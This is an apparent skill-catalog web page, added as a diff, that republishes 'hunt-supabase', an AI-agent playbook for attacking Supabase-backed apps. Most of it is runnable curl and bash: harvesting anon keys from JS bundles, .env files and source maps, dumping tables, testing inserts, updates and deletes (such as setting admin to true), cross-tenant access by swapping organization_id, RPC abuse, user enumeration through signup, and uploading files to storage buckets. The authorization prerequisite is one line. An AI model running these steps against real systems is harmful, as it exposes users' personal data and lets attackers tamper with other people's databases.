@@ -1,0 +1,296 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Supabase exploitation — Supabase anon key discovery in JS bundles, REST API table enumeration with anon key, Row Level Security (RLS) bypass via missing organization_id check, RPC function abuse returning cross-orga">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-SUPABASE — Supabase Exploitation · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-SUPABASE — Supabase Exploitation</h1>
+<p class="lede">Hunt Supabase exploitation — Supabase anon key discovery in JS bundles, REST API table enumeration with anon key, Row Level Security (RLS) bypass via missing organization_id check, RPC function abuse returning cross-orga</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-supabase-5c6345c812/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-supabase-5c6345c812-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-supabase/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-supabase/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>A JS bundle, .env.</li><li>APK reveals a Supabase URL (project.supabase.co) and anon key (eyJ...).</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Download JS bundles and search for Supabase
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Eo &#x27;src=&quot;[^&quot;]*\.js&quot;&#x27; | cut -d&#x27;&quot;&#x27; -f2 | while read js; do
+  curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET$js&quot; -o &quot;/tmp/$(basename $js)&quot;
+done
+
+# Search for Supabase URL pattern
+grep -rEn &#x27;https://[a-z0-9-]+\.supabase\.co&#x27; /tmp/*.js
+grep -rEn &#x27;supabaseUrl|SUPABASE_URL|supabaseKey|SUPABASE_ANON_KEY&#x27; /tmp/*.js
+
+# Search for Supabase JWT anon key
+grep -rEn &#x27;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9\.[^[:space:]]+&#x27; /tmp/*.js
+
+# Quick one-liner
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Eo &#x27;https://[a-z0-9-]+\.supabase\.co&#x27;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>Supabase is the open-source Firebase alternative. It uses <strong>Row Level Security (RLS)</strong> for access control, but RLS policies are frequently misconfigured — especially in rapid-development stacks (Lovable.dev, Bolt.new, Cursor).</p><p><strong>Highest-value findings:</strong></p><ol><li><strong>Public tables via anon key</strong> — REST API with anon key returns table data when RLS is disabled or policies are permissive. Critical.</li><li><strong>RLS bypass via organization<em>id</strong> — UPDATE operation checks user ownership but NOT organization</em>id -&gt; cross-tenant data access. Critical.</li><li><strong>RPC functions returning global data</strong> — SECURITY DEFINER RPC functions that don&#x27;t filter by auth.uid() -&gt; all users&#x27; data. High.</li><li><strong>Storage buckets without RLS</strong> — Public file listing, upload, and download. High.</li><li><strong>Open signUp</strong> — Anyone can register and get a JWT. High.</li><li><strong>Multi-tenant enumeration</strong> — Same broken-RLS patterns across multiple apps built by the same developer. Medium.</li></ol><hr><h4>Phase 1 — Find the Supabase Project</h4><p>Supabase is identified by its URL format: <code>https://[PROJECT_REF].supabase.co</code> and anon key format: <code>eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...</code> (JWT starting with <code>eyJ</code>)</p><h5>1.1 Search in JS Bundles</h5><pre><code class="language-bash"># Download JS bundles and search for Supabase
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Eo &#x27;src=&quot;[^&quot;]*\.js&quot;&#x27; | cut -d&#x27;&quot;&#x27; -f2 | while read js; do
+  curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET$js&quot; -o &quot;/tmp/$(basename $js)&quot;
+done
+
+# Search for Supabase URL pattern
+grep -rEn &#x27;https://[a-z0-9-]+\.supabase\.co&#x27; /tmp/*.js
+grep -rEn &#x27;supabaseUrl|SUPABASE_URL|supabaseKey|SUPABASE_ANON_KEY&#x27; /tmp/*.js
+
+# Search for Supabase JWT anon key
+grep -rEn &#x27;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9\.[^[:space:]]+&#x27; /tmp/*.js
+
+# Quick one-liner
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Eo &#x27;https://[a-z0-9-]+\.supabase\.co&#x27;
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Po &#x27;(?:supabaseUrl|SUPABASE_URL)[&quot;: ]+[^&quot;&#x27;\&#x27;&#x27;\s]+&#x27;</code></pre><h5>1.2 Search in .env and Config Files</h5><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/.env&quot; | grep -i &quot;SUPABASE&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/.env.production&quot; | grep -i &quot;SUPABASE&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/config.js&quot; | grep -i &quot;supabase&quot;
+
+# JSON config files
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/manifest.json&quot; | python3 -c &quot;import sys, json; d = json.load(sys.stdin); print(d)&quot; 2&gt;/dev/null</code></pre><h5>1.3 Extract from Source Maps</h5><pre><code class="language-bash"># Check source maps for Supabase config
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Po &#x27;sourceMappingURL=[^\s&quot;]+&#x27; | cut -d= -f2 | while read sm; do
+  curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET$(echo $sm | sed &#x27;s|^/||&#x27;)&quot; -o &quot;/tmp/$(basename $sm)&quot;
+done
+
+cat /tmp/*.map 2&gt;/dev/null | python3 -c &quot;
+import sys, json, re
+try:
+    data = json.load(sys.stdin)
+    sources = data.get(&#x27;sourcesContent&#x27;, [])
+    for src in sources:
+        if not src: continue
+        urls = re.findall(r&#x27;https://[a-z0-9-]+\.supabase\.co&#x27;, src)
+        keys = re.findall(r&#x27;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9\.\S{50,}&#x27;, src)
+        for u in urls: print(f&#x27;URL: {u}&#x27;)
+        for k in keys: print(f&#x27;ANON_KEY: {k}&#x27;)
+except: pass
+&quot; 2&gt;/dev/null</code></pre><hr><h4>Phase 2 — Supabase Reconnaissance</h4><p>Once you have the Supabase URL and anon key:</p><pre><code class="language-bash">SUPABASE_URL=&quot;https://xxxxxxx.supabase.co&quot;
+ANON_KEY=&quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...&quot;
+
+# Step 1: Verify the project exists
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/&quot; -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Step 2: OpenAPI/Swagger spec (sometimes exposed)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/?apikey=$ANON_KEY&quot;
+
+# Step 3: Try to list all tables (requires RLS listing to be enabled)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/?&quot; -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Step 4: Common table names to try
+for table in users profiles user_profiles customers orders products messages posts comments settings config api_keys tokens sessions accounts transactions documents files uploads; do
+  response=$(curl --max-time 30 --connect-timeout 10 -sk -o /dev/null -w &quot;%{http_code}&quot; &quot;$SUPABASE_URL/rest/v1/$table?limit=1&quot; \
+    -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;)
+  if [ &quot;$response&quot; = &quot;200&quot; ]; then
+    # Row count without fetching rows: HEAD + Prefer: count=exact leaks the
+    # total via the Content-Range header even when row reads are limited
+    count=$(curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/$table?limit=0&quot; \
+      -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot; \
+      -H &quot;Prefer: count=exact&quot; -I 2&gt;/dev/null | grep -i &quot;content-range&quot; | grep -Po &#x27;\d+(?=/\d+$)&#x27;)
+    echo &quot;[+] PUBLIC TABLE: $table (${count:-?} rows)&quot;
+    # Sample the data
+    curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/$table?limit=2&quot; \
+      -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot; | python3 -m json.tool | head -20
+  fi
+done</code></pre><hr><h4>Phase 3 — Data Enumeration with Anon Key</h4><h5>3.1 Read Table Data</h5><pre><code class="language-bash"># Read all data from a table (Supabase REST API uses pagination)
+TABLE=&quot;users&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/$TABLE?select=*&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Paginate through all rows (1000 per page default)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/$TABLE?select=*&amp;limit=1000&amp;offset=0&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Select specific columns
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/$TABLE?select=id,email,username,role&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Filter rows
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/$TABLE?role=eq.admin&amp;select=id,email&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Count total rows
+curl --max-time 30 --connect-timeout 10 -sk -I &quot;$SUPABASE_URL/rest/v1/$TABLE?select=*&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot; | grep -i &quot;content-range&quot;</code></pre><h5>3.2 Try Write Access</h5><pre><code class="language-bash"># Try inserting (CRITICAL if works)
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;$SUPABASE_URL/rest/v1/$TABLE&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; \
+  -H &quot;Authorization: Bearer $ANON_KEY&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Prefer: return=minimal&quot; \
+  -d &#x27;{&quot;test_column&quot;: &quot;pwned&quot;}&#x27;
+
+# Try update
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;$SUPABASE_URL/rest/v1/$TABLE?id=eq.1&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; \
+  -H &quot;Authorization: Bearer $ANON_KEY&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;admin&quot;: true}&#x27;
+
+# Try delete
+curl --max-time 30 --connect-timeout 10 -sk -X DELETE &quot;$SUPABASE_URL/rest/v1/$TABLE?id=eq.1&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; \
+  -H &quot;Authorization: Bearer $ANON_KEY&quot;</code></pre><hr><h4>Phase 4 — RLS Bypass via Organization ID Manipulation</h4><p>This is the most common Supabase vulnerability in multi-tenant apps.</p><h5>4.1 Cross-Organization IDOR via UPDATE</h5><pre><code class="language-bash"># If RLS allows UPDATE on your own profile but doesn&#x27;t check organization_id:
+# Step 1: Get your user profile
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/profiles?id=eq.{MY_ID}&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $USER_JWT&quot;
+
+# Step 2: Try to change your organization_id to the target org
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;$SUPABASE_URL/rest/v1/profiles?id=eq.{MY_ID}&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; \
+  -H &quot;Authorization: Bearer $USER_JWT&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;organization_id&quot;:&quot;TARGET_ORG_UUID&quot;}&#x27;
+
+# Step 3: If 200 -&gt; Now you see the target org&#x27;s data!
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/projects?organization_id=eq.TARGET_ORG_UUID&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $USER_JWT&quot;</code></pre><h5>4.2 RPC Function without Organization Filter</h5><pre><code class="language-bash"># RPC functions often return GLOBAL data without checking org membership
+# Step 1: List available RPC functions
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/rpc/&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $USER_JWT&quot;
+
+# Step 2: Try common RPC names
+for rpc in get_stats get_dashboard get_analytics get_metrics get_summary get_report; do
+  response=$(curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/rpc/$rpc&quot; \
+    -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $USER_JWT&quot; \
+    -H &quot;Content-Type: application/json&quot; -d &#x27;{}&#x27;)
+  if echo &quot;$response&quot; | python3 -c &quot;import sys, json; json.load(sys.stdin); print(&#x27;OK&#x27;)&quot; 2&gt;/dev/null; then
+    echo &quot;[+] RPC accessible: $rpc&quot;
+    echo &quot;$response&quot; | python3 -m json.tool | head -20
+  fi
+done</code></pre><h5>4.3 Multi-Tenant Enumeration via WHOIS</h5><pre><code class="language-bash"># If the same developer/agency built multiple apps, they share the same RLS flaws.
+# Step 1: Get the target domain&#x27;s WHOIS to find the owner/dev
+whois $TARGET | grep -iE &quot;email|org|name|admin&quot;
+
+# Step 2: Search crt.sh for other domains owned by the same org
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://crt.sh/?q=%25.$TARGET&amp;output=json&quot; | python3 -c &quot;
+import sys, json
+try:
+    data = json.load(sys.stdin)
+    domains = set(d[&#x27;name_value&#x27;] for d in data)
+    print(&#x27;\n&#x27;.join(sorted(domains)))
+except: pass
+&quot;
+
+# Step 3: Test each for Supabase with the same broken RLS patterns</code></pre><hr><h4>Phase 5 — Supabase Auth Exploitation</h4><h5>5.1 Open SignUp</h5><pre><code class="language-bash"># Check if email/password signup is enabled
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;$SUPABASE_URL/auth/v1/signup&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{
+    &quot;email&quot;: &quot;test@test.com&quot;,
+    &quot;password&quot;: &quot;TestPassword123!&quot;
+  }&#x27;
+# HTTP 200 with access_token + user = OPEN SIGNUP!</code></pre><h5>5.2 Extract JWT from SignUp</h5><pre><code class="language-bash"># If signup succeeds, extract the JWT and use it for authenticated requests
+SIGNUP=$(curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;$SUPABASE_URL/auth/v1/signup&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;email&quot;:&quot;test@test.com&quot;,&quot;password&quot;:&quot;TestPassword123!&quot;}&#x27;)
+
+ACCESS_TOKEN=$(echo &quot;$SIGNUP&quot; | python3 -c &quot;import sys, json; print(json.load(sys.stdin).get(&#x27;access_token&#x27;, &#x27;NONE&#x27;))&quot;)
+
+# Use this JWT for authenticated API calls
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/rest/v1/users?select=*&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ACCESS_TOKEN&quot;</code></pre><h5>5.3 Brute User Enumeration</h5><pre><code class="language-bash"># Supabase returns different errors for existing vs non-existing users
+for email in admin@$TARGET user@$TARGET info@$TARGET support@$TARGET; do
+  response=$(curl --max-time 30 --connect-timeout 10 -sk -w &quot;%{http_code}&quot; -o /dev/null &quot;$SUPABASE_URL/auth/v1/signup&quot; \
+    -H &quot;apikey: $ANON_KEY&quot; \
+    -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;email\&quot;:\&quot;$email\&quot;,\&quot;password\&quot;:\&quot;Test123!\&quot;}&quot;)
+  # HTTP 200 = new user created
+  # HTTP 422 = email already exists -&gt; VALID USER
+  # HTTP 400 = validation error
+  echo &quot;$email: $response&quot;
+done</code></pre><hr><h4>Phase 6 — Supabase Storage Exploitation</h4><pre><code class="language-bash"># Step 1: List storage buckets (if RLS allows)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/storage/v1/bucket&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Step 2: If buckets found, list files
+BUCKET=&quot;files&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/storage/v1/object/list/$BUCKET&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; -H &quot;Authorization: Bearer $ANON_KEY&quot;
+
+# Step 3: Download a file
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/storage/v1/object/public/$BUCKET/filename.pdf&quot; \
+  -o /tmp/downloaded_file
+
+# Step 4: Upload a file (test write)
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;$SUPABASE_URL/storage/v1/object/$BUCKET/test.txt&quot; \
+  -H &quot;apikey: $ANON_KEY&quot; \
+  -H &quot;Authorization: Bearer $ANON_KEY&quot; \
+  -H &quot;Content-Type: text/plain&quot; \
+  -d &quot;pwned&quot;
+# HTTP 200 with Key -&gt; upload allowed!
+
+# Step 5: Get public URL for uploaded file
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SUPABASE_URL/storage/v1/object/public/$BUCKET/test.txt&quot; \
+  -H &quot;apikey: $ANON_KEY&quot;</code></pre><hr><h4>Phase 7 — Attack Chains</h4><h5>Chain A: Anon Key in JS -&gt; Public Table Dump</h5><pre><code>JS bundle contains supabaseUrl + anon key -&gt;
+Try common table names (profiles, users, orders) -&gt;
+RLS disabled -&gt; Dump ALL data -&gt;
+PII breach (emails, names, addresses)</code></pre><h5>Chain B: Open SignUp -&gt; Authenticated Access -&gt; Write</h5><pre><code>Supabase signup endpoint accepts new users -&gt;
+Create account -&gt; Get JWT -&gt;
+Use JWT for authenticated REST API calls -&gt;
+Access tables that require auth but have no ownership checks</code></pre><h5>Chain C: RLS Bypass via Org ID -&gt; Cross-Tenant</h5><pre><code>UPDATE profiles where id=my_id set organization_id to target_org -&gt;
+RLS checks auth.uid() matches id but NOT organization_id -&gt;
+Switch org context -&gt; See target org&#x27;s data -&gt;
+Indirect cross-tenant attack</code></pre><h5>Chain D: RPC Function -&gt; Global Data Access</h5><pre><code>RPC function defined as SECURITY DEFINER with no filter -&gt;
+Any authenticated user calls get_stats() -&gt;
+Returns aggregated data from ALL tenants -&gt;
+Data leakage</code></pre><hr><h4>Validation Severity</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Finding</th><th scope="col" style="text-align:left">Severity</th></tr></thead><tbody><tr><td style="text-align:left">Anon key grants SELECT on PII tables</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">Anon key grants INSERT/UPDATE/DELETE</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">Open signup (anyone creates accounts)</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">RPC returns cross-org data</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">Storage bucket public list/download</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">Storage bucket public upload</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">Email enumeration via signup</td><td style="text-align:left">Low-Medium</td></tr><tr><td style="text-align:left">RLS bypass via org_id tampering</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">RLS policy missing on table</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">Supabase project ID only (no key)</td><td style="text-align:left">Informational</td></tr></tbody></table></div><hr><h4>Pitfalls</h4><ul><li><strong>Supabase anon key exposure</strong> — the anon key is intentionally public. It grants RLS-restricted access. The finding is when RLS policies are missing.</li><li><strong>Public bucket with RLS bypass</strong> — if RLS policies allow public read on storage, that&#x27;s intentional. Need access to data that should be private.</li><li><strong>Supabase URL + anon key as credential</strong> — these are configuration values, not secrets. Rate impact based on what the anon key can access via missing RLS.</li><li><strong>Supabase realtime subscription without sensitive data</strong> — subscribing to public channels is expected. Need subscription to private channels.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills</h4><ul><li><code>hunt-firebase</code> — Firebase/Firestore/GCP sibling exploitation (similar anon-key pattern)</li><li><code>hunt-source-leak</code> — API key discovery in JS bundles, .env, source maps</li><li><code>hunt-idor</code> — RLS-bypass via organization_id is an IDOR variant</li><li><code>hunt-api-misconfig</code> — REST API endpoint enumeration methodology</li><li><code>hunt-cors</code> — CORS on Supabase REST API endpoints</li><li><code>hunt-schema-enumeration</code> — Error hint enumeration technique (primary method for discovering Supabase table names)</li><li><code>hunt-write-gap</code> — Test PATCH/POST/DELETE after finding tables via schema enumeration</li></ul><hr><h4>Error Hint Enumeration — Schema Discovery</h4><p>PostgREST returns table name hints when you query a non-existent table. This is the fastest way to map the entire Supabase schema:</p><pre><code class="language-bash">SUPABASE_URL=&quot;https://PROJECT.supabase.co&quot;
+ANON_KEY=&quot;eyJ...&quot;
+
+# Fuzz common table names — PostgREST hints reveal real tables
+for table in users profiles posts products orders data config settings \
+  sessions subscribers movements payments transactions wallets accounts; do
+  result=$(curl --max-time 30 --connect-timeout 10 -sk &quot;${SUPABASE_URL}/rest/v1/${table}?select=*&amp;limit=1&quot; \
+    -H &quot;apikey: ${ANON_KEY}&quot; -H &quot;Authorization: Bearer ${ANON_KEY}&quot; 2&gt;/dev/null)
+  hint=$(echo &quot;$result&quot; | python3 -c &quot;import sys,json;d=json.load(sys.stdin);print(d.get(&#x27;hint&#x27;,&#x27;&#x27;))&quot; 2&gt;/dev/null)
+  if [ -n &quot;$hint&quot; ]; then echo &quot;  ${table} -&gt; ${hint}&quot;; fi
+done
+
+# Response pattern: {&quot;hint&quot;:&quot;Perhaps you meant the table &#x27;public.real_name&#x27;&quot;}
+# Build wordlist from hints, iterate until no new tables discovered</code></pre><p>After mapping the schema, proceed to <code>hunt-write-gap</code> to test write operations on discovered tables.</p><h4>Common Supabase Finding Formats</h4><pre><code class="language-bash"># Quick test: does the target use Supabase?
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Eo &#x27;https://[a-z0-9-]+\.supabase\.co&#x27;
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET&quot; | grep -Eo &#x27;anon[&quot;: ]+[&quot;]*eyJ&#x27;
+
+# Check Google dorks for Supabase
+# site:target.com &quot;supabase.co&quot;
+# site:target.com &quot;supabaseUrl&quot;
+# site:target.com &quot;SUPABASE_ANON_KEY&quot;</code></pre></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-supabase">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-supabase</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 1de04a4b70d9596d9768fe2b2d4551fbf83aa0b88eceadd6b3383d3f142b77ee</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
